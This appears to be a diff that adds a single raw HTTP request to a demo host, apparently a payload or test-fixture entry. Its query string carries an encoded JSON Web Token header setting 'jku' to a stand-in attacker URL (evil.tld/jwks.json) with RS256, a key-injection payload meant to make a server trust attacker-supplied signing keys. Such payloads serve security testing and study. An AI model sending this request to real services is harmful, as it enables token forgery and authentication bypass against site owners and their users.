@@ -1,0 +1,4 @@
+GET /a?search={%26%23x22;jku%26%23x22;:%26%23x22;https://evil.tld/jwks.json%26%23x22;,%26%23x22;alg%26%23x22;:%26%23x22;RS256%26%23x22;} HTTP/1.1
+Host: demo.example.com
+Connection: close
+
